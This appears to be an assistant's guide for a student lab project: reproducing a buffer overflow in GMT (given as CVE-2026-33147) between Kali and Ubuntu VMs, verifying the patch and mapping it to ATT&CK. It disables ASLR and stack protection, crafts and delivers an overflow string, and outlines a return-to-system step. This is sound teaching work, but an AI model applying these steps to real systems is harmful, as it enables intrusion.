@@ -1,0 +1,90 @@
+Now that you have your two machines ready, we will treat **Kali** as the Attacker and **Ubuntu** as the Victim. This setup perfectly satisfies the "Local Private Setup" requirement of your project.
+
+To make this work, the two VMs must be able to "talk" to each other over a private virtual network.
+
+---
+
+### Step 1: Network Configuration (VMware)
+For a secure lab, you don't want your exploits leaking into your home network.
+1.  In VMware, go to the settings for **both** VMs.
+2.  Change the **Network Adapter** to **Host-Only**.
+3.  Boot both machines.
+4.  Find their IP addresses by typing `ip a` in the terminals.
+    * *Example:* Kali is `192.168.10.1` and Ubuntu is `192.168.10.2`.
+5.  Test the connection: From Kali, type `ping 192.168.10.2`.
+
+---
+
+### Step 2: Victim Setup (Ubuntu)
+You must prepare the "vulnerable" target.
+1.  **Install dependencies:**
+    `sudo apt install build-essential cmake libcurl4-gnutls-dev libnetcdf-dev`
+2.  **Download and Downgrade GMT:**
+    ```bash
+    git clone https://github.com/GenericMappingTools/gmt.git
+    cd gmt
+    git checkout 0ad2b49^  # Move to the vulnerable version
+    ```
+3.  **Disable OS Protections (The "Technical Depth" Step):**
+    For your demo to work reliably, tell the computer to stop defending itself:
+    `sudo sysctl -w kernel.randomize_va_space=0`
+4.  **Compile with Vulnerabilities:**
+    ```bash
+    mkdir build && cd build
+    cmake -DCMAKE_C_FLAGS="-fno-stack-protector -z execstack" ..
+    make
+    ```
+
+
+
+---
+
+### Step 3: The Attack (Kali to Ubuntu)
+Since this is a local buffer overflow, the "attack" usually involves the attacker placing a malicious file on the system or convincing the user to run a command.
+
+**Scenario: The Malicious Dataset Path**
+1.  **On Kali:** Create the "Exploit" string.
+    ```bash
+    python3 -c "print('A' * 5000)" > payload.txt
+    ```
+2.  **Transfer the Payload:** In a real attack, this would be via email or download. For your lab, you can use a simple Python web server on Kali:
+    `python3 -m http.server 80`
+3.  **On Ubuntu (The Victim):** Download the malicious payload:
+    `wget http://192.168.10.1/payload.txt`
+4.  **The Trigger:** Run the vulnerable GMT tool with the payload:
+    `./bin/gmt which $(cat payload.txt)`
+    * **Result:** You will see `Segmentation fault (core dumped)`.
+
+---
+
+### Step 4: Demonstrating Arbitrary Code (ACE)
+To show you can run commands (Task 3), you need to change the payload from just `A`s to a specific command.
+
+**On Kali:** Create a script that tries to open the calculator on the Ubuntu machine.
+1.  Find the address of the `system` function in the Ubuntu GMT binary using `gdb`.
+2.  Craft a payload that overwrites the return address with that location.
+3.  When the victim runs the command, the calculator (`xcalc`) will pop up.
+
+
+
+---
+
+### Step 5: Mitigation & Proof (Task 3)
+Now you must prove the fix works.
+1.  **Apply the Patch:** On Ubuntu, go back to the GMT folder and run:
+    `git checkout 0ad2b49` (This is the official fix commit).
+2.  **Re-compile:**
+    `make clean && make`
+3.  **Test Again:** Run the exact same `payload.txt` from Step 3.
+4.  **The Proof:** The program should now print an error message like "Path too long" or simply exit cleanly without a crash.
+
+---
+
+### Summary for your Report
+* **Target:** GMT (Generic Mapping Tools).
+* **CVE:** 2026-33147.
+* **ATT&CK Mapping:** * **T1203** (Exploitation for Client Execution).
+    * **T1499** (Endpoint DoS).
+* **The Demo:** Show the "Side-by-Side" view—the Kali terminal sending the file and the Ubuntu terminal crashing, then succeeding after the patch.
+
+This 2-VM setup is exactly what professors look for because it shows a clear boundary between the attacker's actions and the victim's environment. Are you comfortable with the `git` and `cmake` commands, or should we troubleshoot those first?
